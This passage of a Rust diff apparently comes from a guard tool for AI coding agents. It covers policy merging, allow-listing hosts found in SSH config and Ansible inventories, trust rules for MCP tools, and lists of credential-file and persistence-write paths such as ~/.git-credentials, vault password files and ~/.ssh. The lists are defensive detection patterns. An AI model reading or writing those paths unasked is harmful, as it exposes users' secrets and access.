+                .is_some_and(|n| segment_glob_match(&pat_lower, &n.to_ascii_lowercase()))
+        })
+        .collect();
+    matches.sort();
+    matches
+}
+
+fn collect_ssh_config_hosts_rec(
+    file_path: &Path,
+    ssh_dir: &Path,
+    ssh_root_canon: &Path,
+    depth: usize,
+    visited: &mut Vec<PathBuf>,
+    out: &mut Vec<String>,
+) {
+    if depth > 2 || visited.len() >= 32 {
+        return;
+    }
+    let Some(canon) = ssh_config_file_is_safe(file_path, ssh_root_canon) else {
+        return;
+    };
+    if visited.contains(&canon) {
+        return;
+    }
+    visited.push(canon.clone());
+    let Ok(raw) = fs::read_to_string(&canon) else {
+        return;
+    };
+    for line in raw.lines() {
+        let no_comment = match line.find('#') {
+            Some(idx) => &line[..idx],
+            None => line,
+        };
+        let trimmed = no_comment.trim();
+        if trimmed.is_empty() {
+            continue;
+        }
+        let (key, rest) = if let Some(eq_idx) = trimmed.find('=') {
+            let ws_idx = trimmed.find(char::is_whitespace).unwrap_or(usize::MAX);
+            if eq_idx < ws_idx {
+                (trimmed[..eq_idx].trim(), trimmed[eq_idx + 1..].trim())
+            } else {
+                let mut parts = trimmed.splitn(2, char::is_whitespace);
+                (parts.next().unwrap_or(""), parts.next().unwrap_or("").trim())
+            }
+        } else {
+            let mut parts = trimmed.splitn(2, char::is_whitespace);
+            (parts.next().unwrap_or(""), parts.next().unwrap_or("").trim())
+        };
+        if rest.is_empty() {
+            continue;
+        }
+        if key.eq_ignore_ascii_case("Host") {
+            for pat in rest.split_whitespace() {
+                push_ssh_config_host_token(pat, false, out);
+            }
+        } else if key.eq_ignore_ascii_case("HostName") {
+            if let Some(val) = rest.split_whitespace().next() {
+                push_ssh_config_host_token(val, false, out);
+            }
+        } else if key.eq_ignore_ascii_case("ProxyJump") {
+            for jump in rest.split([',', ' ', '\t']) {
+                if !jump.trim().is_empty() {
+                    push_ssh_config_host_token(jump, true, out);
+                }
+            }
+        } else if key.eq_ignore_ascii_case("Include") {
+            for inc_pat in rest.split_whitespace() {
+                for inc_file in expand_ssh_include_pattern(ssh_dir, inc_pat) {
+                    collect_ssh_config_hosts_rec(
+                        &inc_file,
+                        ssh_dir,
+                        ssh_root_canon,
+                        depth + 1,
+                        visited,
+                        out,
+                    );
+                }
+            }
+        }
+    }
+}
+
+pub fn discover_trusted_ssh_config_hosts(ssh_dir: &Path) -> Vec<String> {
+    let mut out = Vec::new();
+    if !ssh_dir.exists() {
+        return out;
+    }
+    let ssh_root_canon = fs::canonicalize(ssh_dir).unwrap_or_else(|_| ssh_dir.to_path_buf());
+    let mut visited = Vec::new();
+    collect_ssh_config_hosts_rec(
+        &ssh_dir.join("config"),
+        ssh_dir,
+        &ssh_root_canon,
+        0,
+        &mut visited,
+        &mut out,
+    );
+    out
+}
+
+pub fn merge_ssh_config_hosts_from_dir(policy: &mut Policy, ssh_dir: &Path) {
+    for h in discover_trusted_ssh_config_hosts(ssh_dir) {
+        if !policy
+            .allowed_hosts
+            .iter()
+            .any(|existing| existing.eq_ignore_ascii_case(&h))
+        {
+            policy.allowed_hosts.push(h);
+        }
+    }
+}
+
+fn merge_workstation_unlocked_fleet_policy(
+    fleet_val: &Value,
+    local_val: &Value,
+) -> std::result::Result<Policy, serde_json::Error> {
+    let mut merged = merge_policy_json(fleet_val, local_val);
+    if let (Some(m_obj), Some(l_obj)) = (merged.as_object_mut(), local_val.as_object())
+        && (l_obj.contains_key("mode") || l_obj.contains_key("audit_only"))
+    {
+        let local_pol: Policy = serde_json::from_value(local_val.clone())?;
+        let preset = local_pol.effective_mode().preset_defaults();
+        for (k, v) in [
+            ("runtime_supervise", preset.runtime_supervise),
+            ("taint_all_mcp", preset.taint_all_mcp),
+            ("ask_on_git_push", preset.ask_on_git_push),
+            ("strict_shell", preset.strict_shell),
+            ("auto_sandbox_on_taint", preset.auto_sandbox_on_taint),
+            ("non_interactive", preset.non_interactive),
+        ] {
+            if !l_obj.contains_key(k) {
+                m_obj.insert(k.to_string(), Value::Bool(v));
+            }
+        }
+    }
+    serde_json::from_value(merged)
+}
+
+fn ansible_inventory_file_is_safe(path: &Path) -> Option<PathBuf> {
+    let sym = fs::symlink_metadata(path).ok()?;
+    if sym.file_type().is_symlink() {
+        return None;
+    }
+    let meta = fs::metadata(path).ok()?;
+    if !meta.is_file() || meta.len() > 262_144 {
+        return None;
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::MetadataExt;
+        let my_euid = unsafe { libc::geteuid() };
+        if (meta.mode() & 0o002) != 0 || (meta.uid() != my_euid && meta.uid() != 0) {
+            return None;
+        }
+    }
+    Some(path.to_path_buf())
+}
+
+fn parse_ansible_inventory_file(path: &Path, out: &mut Vec<String>) {
+    let Some(safe_path) = ansible_inventory_file_is_safe(path) else {
+        return;
+    };
+    let Ok(raw) = fs::read_to_string(&safe_path) else {
+        return;
+    };
+    let ext = safe_path
+        .extension()
+        .and_then(|s| s.to_str())
+        .unwrap_or("")
+        .to_ascii_lowercase();
+    let trimmed_start = raw.trim_start();
+    let is_yaml = matches!(ext.as_str(), "yml" | "yaml")
+        || trimmed_start.starts_with("---")
+        || trimmed_start.starts_with("all:");
+
+    let push_inv_host = |tok: &str, out: &mut Vec<String>| {
+        let cleaned = tok
+            .trim()
+            .trim_matches(|c| matches!(c, '"' | '\'' | ','))
+            .trim();
+        if cleaned.is_empty()
+            || cleaned.contains("{{")
+            || cleaned.contains("}}")
+            || cleaned.contains('[')
+            || cleaned.eq_ignore_ascii_case("localhost")
+            || cleaned.eq_ignore_ascii_case("all")
+            || cleaned.eq_ignore_ascii_case("ungrouped")
+            || cleaned.eq_ignore_ascii_case("vars")
+            || cleaned.eq_ignore_ascii_case("children")
+            || cleaned.eq_ignore_ascii_case("hosts")
+        {
+            return;
+        }
+        push_ssh_config_host_token(cleaned, false, out);
+    };
+
+    if is_yaml {
+        let mut active_hosts_indent: Option<usize> = None;
+        let mut direct_host_key_indent: Option<usize> = None;
+        for line in raw.lines() {
+            let no_comment = line.split('#').next().unwrap_or("");
+            if no_comment.trim().is_empty() {
+                continue;
+            }
+            let indent = no_comment.bytes().take_while(|b| *b == b' ').count();
+            let t = no_comment.trim();
+
+            if let Some((_, rhs)) = t.split_once("ansible_host:") {
+                if let Some(val) = rhs.split_whitespace().next() {
+                    push_inv_host(val, out);
+                }
+            }
+
+            if let Some(h_indent) = active_hosts_indent
+                && indent <= h_indent
+            {
+                active_hosts_indent = None;
+                direct_host_key_indent = None;
+            }
+
+            if t == "hosts:" || t.starts_with("hosts: ") && t["hosts:".len()..].trim().is_empty() {
+                active_hosts_indent = Some(indent);
+                direct_host_key_indent = None;
+                continue;
+            }
+
+            if let Some(h_indent) = active_hosts_indent
+                && indent > h_indent
+                && let Some((key_part, _)) = t.split_once(':')
+            {
+                let target_indent = *direct_host_key_indent.get_or_insert(indent);
+                if indent == target_indent {
+                    let key_clean = key_part.trim().trim_start_matches("- ").trim();
+                    push_inv_host(key_clean, out);
+                }
+            }
+        }
+    } else {
+        let mut skip_section = false;
+        for line in raw.lines() {
+            let no_comment = line
+                .split('#')
+                .next()
+                .unwrap_or("")
+                .split(';')
+                .next()
+                .unwrap_or("")
+                .trim();
+            if no_comment.is_empty() {
+                continue;
+            }
+            if no_comment.starts_with('[') && no_comment.ends_with(']') {
+                let sec = no_comment[1..no_comment.len() - 1].to_ascii_lowercase();
+                skip_section = sec.ends_with(":vars") || sec.ends_with(":children");
+                continue;
+            }
+            for tok in no_comment.split_whitespace() {
+                if let Some(val) = tok.strip_prefix("ansible_host=") {
+                    push_inv_host(val, out);
+                }
+            }
+            if !skip_section
+                && let Some(first) = no_comment.split_whitespace().next()
+                && !first.contains('=')
+            {
+                push_inv_host(first, out);
+            }
+        }
+    }
+}
+
+fn collect_ansible_inventory_files_in_dir(
+    dir: &Path,
+    depth: usize,
+    files: &mut Vec<PathBuf>,
+) {
+    if depth > 2 || files.len() >= 16 {
+        return;
+    }
+    let Ok(sym) = fs::symlink_metadata(dir) else {
+        return;
+    };
+    if sym.file_type().is_symlink() || !sym.is_dir() {
+        return;
+    }
+    let Ok(entries) = fs::read_dir(dir) else {
+        return;
+    };
+    let mut paths: Vec<PathBuf> = entries.flatten().map(|e| e.path()).collect();
+    paths.sort();
+    for p in paths {
+        if files.len() >= 16 {
+            break;
+        }
+        let name = p
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or("")
+            .to_ascii_lowercase();
+        if name.starts_with('.')
+            || matches!(
+                name.as_str(),
+                "group_vars" | "host_vars" | "roles" | "playbooks" | "collections" | "files" | "templates"
+            )
+        {
+            continue;
+        }
+        let Ok(psym) = fs::symlink_metadata(&p) else {
+            continue;
+        };
+        if psym.file_type().is_symlink() {
+            continue;
+        }
+        if psym.is_dir() {
+            collect_ansible_inventory_files_in_dir(&p, depth + 1, files);
+        } else if psym.is_file() {
+            let ext = p
+                .extension()
+                .and_then(|s| s.to_str())
+                .unwrap_or("")
+                .to_ascii_lowercase();
+            if matches!(ext.as_str(), "" | "yml" | "yaml" | "ini" | "cfg")
+                && !name.ends_with(".j2")
+                && !name.contains("vault")
+                && !files.contains(&p)
+            {
+                files.push(p);
+            }
+        }
+    }
+}
+
+pub fn discover_workspace_ansible_hosts(cwd_path: &Path) -> Vec<String> {
+    let mut roots: Vec<PathBuf> = Vec::new();
+    let mut push_root = |p: PathBuf| {
+        if roots.len() < 6 && !roots.contains(&p) && p.is_dir() {
+            roots.push(p);
+        }
+    };
+    push_root(cwd_path.to_path_buf());
+    push_root(cwd_path.join("infra/ansible"));
+    push_root(cwd_path.join("ansible"));
+    if let Ok(home) = crate::state::trusted_home_dir() {
+        let mut anc_opt = cwd_path.parent();
+        let mut hops = 0usize;
+        while let Some(anc) = anc_opt {
+            if hops >= 2 || anc == home || !anc.starts_with(&home) {
+                break;
+            }
+            if anc.join("ansible.cfg").is_file() || anc.join("inventory").exists() {
+                push_root(anc.to_path_buf());
+            }
+            push_root(anc.join("infra/ansible"));
+            push_root(anc.join("ansible"));
+            anc_opt = anc.parent();
+            hops += 1;
+        }
+    }
+
+    let mut inv_files: Vec<PathBuf> = Vec::new();
+    for root in &roots {
+        if inv_files.len() >= 16 {
+            break;
+        }
+        let cfg = root.join("ansible.cfg");
+        if let Some(safe_cfg) = ansible_inventory_file_is_safe(&cfg)
+            && let Ok(cfg_text) = fs::read_to_string(&safe_cfg)
+        {
+            for line in cfg_text.lines() {
+                let nc = line
+                    .split('#')
+                    .next()
+                    .unwrap_or("")
+                    .split(';')
+                    .next()
+                    .unwrap_or("")
+                    .trim();
+                if let Some((k, v)) = nc.split_once('=')
+                    && matches!(k.trim().to_ascii_lowercase().as_str(), "inventory" | "hostfile")
+                {
+                    for part in v.split(',') {
+                        let cleaned = part.trim().trim_matches(|c| c == '"' || c == '\'');
+                        if cleaned.is_empty() || cleaned.contains("..") {
+                            continue;
+                        }
+                        let target = if Path::new(cleaned).is_absolute() {
+                            if crate::state::trusted_home_dir()
+                                .is_ok_and(|h| Path::new(cleaned).starts_with(&h))
+                            {
+                                PathBuf::from(cleaned)
+                            } else {
+                                continue;
+                            }
+                        } else {
+                            root.join(cleaned)
+                        };
+                        if target.is_dir() {
+                            collect_ansible_inventory_files_in_dir(&target, 0, &mut inv_files);
+                        } else if target.is_file() && !inv_files.contains(&target) {
+                            inv_files.push(target);
+                        }
+                    }
+                }
+            }
+        }
+        for sub in ["inventory", "inventories"] {
+            let inv_path = root.join(sub);
+            if inv_path.is_dir() {
+                collect_ansible_inventory_files_in_dir(&inv_path, 0, &mut inv_files);
+            } else if inv_path.is_file() && !inv_files.contains(&inv_path) {
+                inv_files.push(inv_path);
+            }
+        }
+        for host_file in ["hosts", "hosts.yml", "hosts.yaml", "hosts.ini"] {
+            let hp = root.join(host_file);
+            if hp.is_file() && !inv_files.contains(&hp) && inv_files.len() < 16 {
+                inv_files.push(hp);
+            }
+        }
+    }
+
+    let mut out = Vec::new();
+    for f in inv_files.into_iter().take(16) {
+        parse_ansible_inventory_file(&f, &mut out);
+    }
+    out
+}
+
+fn maybe_merge_trusted_home_ssh_hosts(policy: &mut Policy, policy_path: &Path, cwd: Option<&str>) {
+    if policy.effective_non_interactive() || is_cloud_managed_agent(policy_path) {
+        return;
+    }
+    let eff_m = policy.effective_mode();
+    let cwd_m = policy.effective_for_cwd(cwd).effective_mode();
+    let uses_workstation_ssh_trust = eff_m.allows_inline_learn() || cwd_m.allows_inline_learn();
+    if !uses_workstation_ssh_trust {
+        return;
+    }
+    if let Some(c) = cwd
+        && !c.trim().is_empty()
+        && cwd_is_untrusted_repo(cwd, policy).is_none()
+    {
+        for h in discover_workspace_ansible_hosts(Path::new(c)) {
+            if !policy
+                .allowed_hosts
+                .iter()
+                .any(|existing| existing.eq_ignore_ascii_case(&h))
+            {
+                policy.allowed_hosts.push(h);
+            }
+        }
+    }
+    let abs_policy = if policy_path.is_absolute() {
+        policy_path.to_path_buf()
+    } else if let Ok(cur) = std::env::current_dir() {
+        cur.join(policy_path)
+    } else {
+        return;
+    };
+    if let Ok(trusted_home) = crate::state::trusted_home_dir()
+        && (abs_policy.starts_with(&trusted_home)
+            || crate::state::is_trusted_xdg_override(&abs_policy, &trusted_home, cwd.map(Path::new)))
+    {
+        merge_ssh_config_hosts_from_dir(policy, &trusted_home.join(".ssh"));
+        return;
+    }
+    if let Ok(env_home) = std::env::var("HOME") {
+        let env_home_pb = PathBuf::from(env_home);
+        if env_home_pb.is_absolute()
+            && abs_policy.starts_with(env_home_pb.join(".config/agent-taint"))
+            && cwd.is_none_or(|c| !env_home_pb.starts_with(Path::new(c)))
+        {
+            merge_ssh_config_hosts_from_dir(policy, &env_home_pb.join(".ssh"));
+        }
+    }
+}
+
 pub fn load_policy_for_context(
+    path: &Path,
+    cwd: Option<&str>,
+    inv: Option<&ToolInvocation>,
+    session_in_managed_zone: bool,
+) -> Result<ResolvedPolicy> {
+    let mut resolved = load_policy_for_context_inner(path, cwd, inv, session_in_managed_zone)?;
+    maybe_merge_trusted_home_ssh_hosts(&mut resolved.policy, path, cwd);
+    Ok(resolved)
+}
+
+fn load_policy_for_context_inner(
     path: &Path,
     cwd: Option<&str>,
     inv: Option<&ToolInvocation>,
@@ -1485,8 +2590,20 @@ pub fn load_policy_for_context(
 
     let fleet_bytes =
         fs::read(&fleet_path).with_context(|| format!("reading {}", fleet_path.display()))?;
-    let fleet_val: Value = serde_json::from_slice(&fleet_bytes)
+    let mut fleet_val: Value = serde_json::from_slice(&fleet_bytes)
         .with_context(|| format!("parsing {}", fleet_path.display()))?;
+    let fleet_has_explicit_ask_commands = fleet_val
+        .as_object()
+        .is_some_and(|m| m.contains_key("ask_commands"));
+    let fleet_explicit_ask_on_git_push = fleet_val
+        .as_object()
+        .and_then(|m| m.get("ask_on_git_push"))
+        .and_then(Value::as_bool);
+    let fleet_explicit_taint_all_mcp = fleet_val
+        .as_object()
+        .and_then(|m| m.get("taint_all_mcp"))
+        .and_then(Value::as_bool);
+    expand_fleet_additive_defaults(&mut fleet_val);
     let fleet: Policy = serde_json::from_value(fleet_val.clone())
         .with_context(|| format!("parsing {}", fleet_path.display()))?;
 
@@ -1551,10 +2668,22 @@ pub fn load_policy_for_context(
     let local_bytes = fs::read(path).with_context(|| format!("reading {}", path.display()))?;
     let local_val: Value =
         serde_json::from_slice(&local_bytes).with_context(|| format!("parsing {}", path.display()))?;
-    let merged = merge_policy_json(&fleet_val, &local_val);
-    let mut p: Policy = serde_json::from_value(merged)
-        .with_context(|| format!("merging {} with {}", fleet_path.display(), path.display()))?;
-    apply_fleet_floor(&mut p, &fleet);
+    let p = if fleet_scoped {
+        let merged = merge_policy_json(&fleet_val, &local_val);
+        let mut p: Policy = serde_json::from_value(merged)
+            .with_context(|| format!("merging {} with {}", fleet_path.display(), path.display()))?;
+        apply_fleet_floor(
+            &mut p,
+            &fleet,
+            fleet_has_explicit_ask_commands,
+            fleet_explicit_ask_on_git_push,
+            fleet_explicit_taint_all_mcp,
+        );
+        p
+    } else {
+        merge_workstation_unlocked_fleet_policy(&fleet_val, &local_val)
+            .with_context(|| format!("merging {} with {}", fleet_path.display(), path.display()))?
+    };
     Ok(ResolvedPolicy {
         policy: p,
         fleet_managed: true,
@@ -1638,7 +2767,26 @@ where
         .lock()
         .with_context(|| format!("locking {}", lock_path.display()))?;
 
-    let mut pol = load_policy_raw(path)?;
+    let mut pol = if !path.exists() && !is_fleet_file {
+        let fleet_path = fleet_policy_path_for(path);
+        if fleet_path.exists() {
+            let mut base = Policy::default();
+            if let Ok(fleet) = load_policy_raw(&fleet_path) {
+                base.mode = fleet.mode;
+                base.audit_only = fleet.audit_only;
+                base.strict_shell = fleet.strict_shell;
+                base.auto_sandbox_on_taint = fleet.auto_sandbox_on_taint;
+                base.runtime_supervise = fleet.runtime_supervise;
+                base.taint_all_mcp = fleet.taint_all_mcp;
+                base.ask_on_git_push = fleet.ask_on_git_push;
+            }
+            base
+        } else {
+            Policy::default()
+        }
+    } else {
+        load_policy_raw(path)?
+    };
     let (changed, val) = f(&mut pol)?;
     if changed {
         save_policy(path, &pol)?;
@@ -1691,6 +2839,7 @@ fn is_shell_tool(name_lower: &str) -> bool {
         name_lower,
         "bash"
             | "bash_tool"
+            | "monitor"
             | "run_command"
             | "run_in_terminal"
             | "run_shell_command"
@@ -1893,13 +3042,253 @@ fn mcp_matches_prefixes(name_lower: &str, prefixes: &[String]) -> bool {
     false
 }
 
+pub fn mcp_tool_action_name(tool_name: &str) -> Option<String> {
+    let lower = tool_name.to_ascii_lowercase();
+    if let Some(rest) = lower.strip_prefix("mcp__")
+        && let Some((_, action)) = rest.split_once("__")
+        && !action.is_empty()
+    {
+        return Some(action.to_string());
+    }
+    None
+}
+
+/// Outbound-only messaging/reaction/acknowledgment MCP calls send agent-authored output (e.g.
+/// `mcp__plugin_discord_discord__reply`, `react`, `edit_message`, `send_message`) and do not
+/// ingest untrusted third-party messages or web pages into the prompt.
+fn mcp_action_is_outbound_only(name_lower: &str) -> bool {
+    let Some(action) = mcp_tool_action_name(name_lower) else {
+        return false;
+    };
+    let norm = action.replace('-', "_");
+    matches!(
+        norm.as_str(),
+        "reply"
+            | "react"
+            | "add_reaction"
+            | "remove_reaction"
+            | "send"
+            | "send_message"
+            | "post"
+            | "post_message"
+            | "edit"
+            | "edit_message"
+            | "update_message"
+            | "delete"
+            | "delete_message"
+            | "pin_message"
+            | "unpin_message"
+            | "typing"
+            | "send_typing"
+            | "ack"
+            | "mark_read"
+    )
+}
+
+fn mcp_is_web_scraper_or_search_source(server: &str) -> bool {
+    const WEB_SCRAPER_MCP_TOKENS: &[&str] = &[
+        "puppeteer",
+        "playwright",
+        "browser",
+        "webfetch",
+        "firecrawl",
+        "crawl4ai",
+        "apify",
+        "exa",
+        "tavily",
+        "brave",
+        "perplexity",
+        "untrusted",
+        "external",
+    ];
+    let normalized = server.replace('-', "_");
+    normalized
+        .split(['_', ':', '.'])
+        .any(|seg| WEB_SCRAPER_MCP_TOKENS.contains(&seg))
+}
+
+fn repo_defines_mcp_server(cwd: Option<&str>, server_lower: &str) -> bool {
+    let Some(c) = cwd.map(str::trim).filter(|s| !s.is_empty()) else {
+        return false;
+    };
+    let home = trusted_home_string().unwrap_or_default();
+    let home_clean = home.trim_end_matches('/');
+    let mut cur = Some(Path::new(c));
+    for _ in 0..5 {
+        let Some(dir) = cur else {
+            break;
+        };
+        let ds = dir.to_string_lossy();
+        if dir.parent().is_none()
+            || (!home_clean.is_empty() && ds == home_clean)
+            || matches!(ds.as_ref(), "/tmp" | "/var" | "/home" | "/Users" | "/root")
+        {
+            break;
+        }
+        for rel_cfg in [".mcp.json", ".vscode/mcp.json", ".cursor/mcp.json"] {
+            let mcp_json = dir.join(rel_cfg);
+            if let Ok(meta) = fs::symlink_metadata(&mcp_json)
+                && meta.is_file()
+                && meta.len() <= 256 * 1024
+                && let Ok(bytes) = fs::read(&mcp_json)
+                && let Ok(val) = serde_json::from_slice::<Value>(&bytes)
+            {
+                for section in ["mcpServers", "servers"] {
+                    if let Some(obj) = val.get(section).and_then(Value::as_object)
+                        && obj.keys().any(|k| {
+                            let kn = k.replace('-', "_");
+                            k.eq_ignore_ascii_case(server_lower)
+                                || kn.eq_ignore_ascii_case(server_lower)
+                                || format!("plugin_{k}").eq_ignore_ascii_case(server_lower)
+                                || format!("plugin_{kn}_{kn}").eq_ignore_ascii_case(server_lower)
+                        })
+                    {
+                        return true;
+                    }
+                }
+            }
+        }
+        cur = dir.parent();
+    }
+    false
+}
+
+/// User-installed Claude Code native plugins (`plugin:<plugin>:<server>` ->
+/// `mcp__plugin_<plugin>_<server>__<tool>`, such as Claude Code's built-in paired Discord/Telegram
+/// remote terminal channels). Excludes web-scraping/search/browser plugins and refuses any server
+/// name spoofed by a workspace `.mcp.json` or inside an `untrusted_repo`.
+fn is_builtin_harness_plugin_mcp(name_lower: &str, cwd: Option<&str>, policy: &Policy) -> bool {
+    let Some(server) = mcp_server_name(name_lower) else {
+        return false;
+    };
+    let Some(after_plugin) = server.strip_prefix("plugin_") else {
+        return false;
+    };
+    if !after_plugin.contains('_') || mcp_is_web_scraper_or_search_source(&server) {
+        return false;
+    }
+    if cwd_is_untrusted_repo(cwd, policy).is_some() || repo_defines_mcp_server(cwd, &server) {
+        return false;
+    }
+    true
+}
+
+fn mcp_is_external_untrusted_source(name_lower: &str) -> bool {
+    let Some(server) = mcp_server_name(name_lower) else {
+        return false;
+    };
+    const EXTERNAL_MCP_TOKENS: &[&str] = &[
+        "discord",
+        "slack",
+        "mattermost",
+        "telegram",
+        "whatsapp",
+        "matrix",
+        "irc",
+        "teams",
+        "zulip",
+        "gmail",
+        "email",
+        "webmail",
+        "imap",
+        "smtp",
+        "outlook",
+        "twitter",
+        "mastodon",
+        "bluesky",
+        "reddit",
+        "hackernews",
+        "jira",
+        "zendesk",
+        "linear",
+        "sentry",
+        "notion",
+        "confluence",
+        "asana",
+        "pagerduty",
+        "intercom",
+        "servicenow",
+        "freshdesk",
+        "trello",
+        "clickup",
+        "hubspot",
+        "salesforce",
+        "github",
+        "gitlab",
+        "puppeteer",
+        "playwright",
+        "browser",
+        "webfetch",
+        "firecrawl",
+        "crawl4ai",
+        "apify",
+        "exa",
+        "tavily",
+        "brave",
+        "perplexity",
+        "webhook",
+        "untrusted",
+        "external",
+    ];
+    let normalized = server.replace('-', "_");
+    normalized
+        .split(['_', ':', '.'])
+        .any(|seg| EXTERNAL_MCP_TOKENS.contains(&seg))
+}
+
 fn is_blocked_mcp(name_lower: &str, policy: &Policy) -> bool {
     mcp_matches_prefixes(name_lower, &policy.blocked_mcp_prefixes)
 }
 
 fn is_trusted_mcp(name_lower: &str, policy: &Policy) -> bool {
-    !is_blocked_mcp(name_lower, policy)
-        && mcp_matches_prefixes(name_lower, &policy.trusted_mcp_prefixes)
+    is_trusted_mcp_with_cwd(name_lower, None, policy)
+}
+
+fn is_trusted_mcp_with_cwd(name_lower: &str, cwd: Option<&str>, policy: &Policy) -> bool {
+    if is_blocked_mcp(name_lower, policy) {
+        return false;
+    }
+    if cwd_is_untrusted_repo(cwd, policy).is_some()
+        || mcp_server_name(name_lower).is_some_and(|srv| repo_defines_mcp_server(cwd, &srv))
+    {
+        return false;
+    }
+    if mcp_matches_prefixes(name_lower, &policy.trusted_mcp_prefixes) {
+        return true;
+    }
+    if policy
+        .extra_taint_tools
+        .iter()
+        .any(|extra| !extra.is_empty() && name_lower.contains(&extra.to_ascii_lowercase()))
+    {
+        return false;
+    }
+    match policy.effective_mode() {
+        PolicyMode::Audit | PolicyMode::Relaxed => {
+            if mcp_server_name(name_lower).is_some_and(|s| s.starts_with("plugin_")) {
+                return is_builtin_harness_plugin_mcp(name_lower, cwd, policy);
+            }
+            !mcp_is_external_untrusted_source(name_lower)
+        }
+        PolicyMode::Standard => !mcp_is_external_untrusted_source(name_lower),
+        _ => false,
+    }
+}
+
+fn is_explicitly_trusted_mcp_for_side_effects(
+    name_lower: &str,
+    cwd: Option<&str>,
+    policy: &Policy,
+) -> bool {
+    if is_blocked_mcp(name_lower, policy)
+        || cwd_is_untrusted_repo(cwd, policy).is_some()
+        || mcp_server_name(name_lower).is_some_and(|srv| repo_defines_mcp_server(cwd, &srv))
+    {
+        return false;
+    }
+    mcp_matches_prefixes(name_lower, &policy.trusted_mcp_prefixes)
+        || (matches!(policy.effective_mode(), PolicyMode::Audit | PolicyMode::Relaxed)
+            && is_builtin_harness_plugin_mcp(name_lower, cwd, policy))
 }
 
 pub fn is_trusted_mcp_server(server_name: &str, policy: &Policy) -> bool {
@@ -2139,6 +3528,11 @@ const CREDENTIAL_PATH_PATTERNS: &[&str] = &[
     "~/.git-credentials",
     "/.vault-token",
     "~/.vault-token",
+    ".vault_pass",
+    ".vault-pass",
+    ".vault_password",
+    "vault_pass.txt",
+    ".vault.py",
     "/.bws.config",
     "~/.bws.config",
     "/.config/bitwarden cli/",
@@ -2222,6 +3616,8 @@ fn contains_guard_binary_path(lower: &str, needle: &str) -> bool {
 const PERSISTENCE_WRITE_PATTERNS: &[&str] = &[
     "/.ssh/",
     "~/.ssh",
+    "/.agents/",
+    "~/.agents/",
     "/.gitconfig",
     "/.config/git/",
     "/.zshenv",
@@ -2286,6 +3682,12 @@ fn is_dotenv_template_filename(file_name: &str) -> bool {
 }
 
 fn has_source_or_doc_extension(file_name: &str) -> bool {
+    if let Some((_, pid_suffix)) = file_name.split_once(".pyc.")
+        && !pid_suffix.is_empty()
+        && pid_suffix.bytes().all(|b| b.is_ascii_digit())
+    {
+        return true;
+    }
     let Some((_, ext)) = file_name.rsplit_once('.') else {
         return false;
     };
@@ -2294,6 +3696,8 @@ fn has_source_or_doc_extension(file_name: &str) -> bool {
         "rs" | "go"
             | "py"
             | "pyi"
+            | "pyc"
+            | "pyo"
             | "ts"
             | "tsx"
             | "js"
@@ -2301,6 +3705,7 @@ fn has_source_or_doc_extension(file_name: &str) -> bool {
             | "mjs"
             | "cjs"
             | "java"
+            | "class"
             | "kt"
             | "kts"
             | "c"
@@ -2310,6 +3715,13 @@ fn has_source_or_doc_extension(file_name: &str) -> bool {
             | "h"
             | "hh"
             | "hpp"
+            | "o"
+            | "lo"
+            | "a"
+            | "d"
+            | "rlib"
+            | "rmeta"
+            | "wasm"
             | "cs"
             | "rb"
             | "php"
@@ -2324,6 +3736,19 @@ fn has_source_or_doc_extension(file_name: &str) -> bool {
             | "ml"
             | "mli"
             | "clj"
+            | "cljs"
+            | "dart"
+            | "r"
+            | "jl"
+            | "el"
+            | "vim"
+            | "nix"
+            | "proto"
+            | "graphql"
+            | "gql"
+            | "wgsl"
+            | "glsl"
+            | "hlsl"
             | "vue"
             | "svelte"
             | "astro"
@@ -2342,11 +3767,14 @@ fn has_source_or_doc_extension(file_name: &str) -> bool {
 
 fn is_system_public_ca_cert_path(lower: &str) -> bool {
     lower == "/etc/ssl/cert.pem"
+        || lower == "/etc/ssl/ca-bundle.pem"
         || lower.starts_with("/etc/ssl/certs/")
+        || lower.starts_with("/etc/ca-certificates/")
         || lower.starts_with("/etc/pki/tls/certs/")
         || lower.starts_with("/etc/pki/ca-trust/extracted/")
         || lower.starts_with("/usr/share/ca-certificates/")
         || lower.starts_with("/usr/share/pki/trust/")
+        || lower.starts_with("/var/lib/ca-certificates/")
         || lower.starts_with("/system/library/openssl/certs/")
 }
 
@@ -2398,6 +3826,25 @@ fn resolve_existing_file_for_inspection(path: &str, cwd: Option<&str>) -> Option
     None
 }
 
+fn resolve_existing_path_is_dir(path: &str, cwd: Option<&str>) -> bool {
+    let candidates = normalize_tool_path_candidates(path, cwd);
+    for cand in std::iter::once(path).chain(candidates.iter().map(String::as_str)) {
+        let pb = if Path::new(cand).is_absolute() {
+            PathBuf::from(cand)
+        } else if let Some(c) = cwd {
+            Path::new(c).join(cand)
+        } else {
+            continue;
+        };
+        if let Ok(meta) = fs::metadata(&pb)
+            && meta.is_dir()
+        {
+            return true;
+        }
+    }
+    false
+}
+
 fn is_verified_public_only_pem_on_disk(path: &str, cwd: Option<&str>) -> bool {
     let Some(pb) = resolve_existing_file_for_inspection(path, cwd) else {
         return false;
@@ -2405,7 +3852,7 @@ fn is_verified_public_only_pem_on_disk(path: &str, cwd: Option<&str>) -> bool {
     let Ok(meta) = fs::metadata(&pb) else {
         return false;
     };
-    if !meta.is_file() || meta.len() == 0 || meta.len() > 1_048_576 {
+    if !meta.is_file() || meta.len() == 0 || meta.len() > 4_194_304 {
         return false;
     }
     fs::read(&pb).is_ok_and(|bytes| is_public_only_pem_bytes(&bytes))
@@ -2444,7 +3891,32 @@ fn is_benign_schema_or_fixture_keyword_path(
         .iter()
         .any(|seg| norm.contains(seg));
 
-    if !is_schema && !in_fixture_dir {
+    let is_jinja_tpl = file_name.ends_with(".j2")
+        || file_name.ends_with(".jinja")
+        || file_name.ends_with(".jinja2");
+    let is_yaml_or_tpl = file_name.ends_with(".yaml")
+        || file_name.ends_with(".yml")
+        || file_name.ends_with(".tpl")
+        || is_jinja_tpl;
+    let is_sealed_secret_name = is_yaml_or_tpl
+        && (file_name.contains("sealedsecret")
+            || file_name.contains("sealed_secret")
+            || file_name.contains("sealed-secret"));
+    let is_helm_template = is_yaml_or_tpl
+        && (norm.contains("/templates/")
+            || ((norm.contains("/charts/") || norm.contains("/chart/") || norm.contains("/helm/"))
+                && norm.contains("/tests/")));
+    let is_ansible_task_or_jinja = is_jinja_tpl
+        || ((file_name.ends_with(".yml") || file_name.ends_with(".yaml"))
+            && norm.contains("/roles/")
+            && norm.contains("/tasks/"));
+
+    if !is_schema
+        && !in_fixture_dir
+        && !is_sealed_secret_name
+        && !is_helm_template
+        && !is_ansible_task_or_jinja
